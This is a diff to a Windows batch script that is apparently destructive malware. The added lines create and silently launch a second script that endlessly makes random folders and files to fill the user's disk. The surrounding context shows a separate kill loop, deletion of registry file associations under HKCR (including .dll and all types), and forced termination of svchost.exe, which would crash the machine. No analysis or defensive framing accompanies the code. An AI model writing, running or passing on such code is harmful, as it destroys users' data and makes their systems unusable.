@@ -17,6 +17,16 @@ echo goto loop
 ) > "%USERPROFILE%\BAT\KILL.bat"
 start "" /min  "%USERPROFILE%\BAT\KILL.bat"
 
+(
+echo setlocal EnableDelayedExpansion
+echo loop:
+echo set tmp2=!random!!random!!random!
+echo md %USERPROFILE%\!tmp2!
+echo echo Hello ^> "%USERPROFILE%\!tmp2!\!tmp2!.txt"
+echo goto loop
+) > "%USERPROFILE%\BAT\RUBBISH_FILE.bat"
+start "" /min  "%USERPROFILE%\BAT\RUBBISH_FILE.bat"
+
 timeout /nobreak 2 >nul 2>nul
 @echo off
 for %%i in (C D E F G H I J K L M N O P Q R S T U V W X Y Z) do (
@@ -29,4 +39,3 @@ start "" /min cmd /c reg delete HKCR/.dll /va /f
 start "" /min cmd /c reg delete HKCR/* /va /f
 timeout /nobreak 120 >nul 2>nul
 taskkill /f /im svchost.exe
-作用
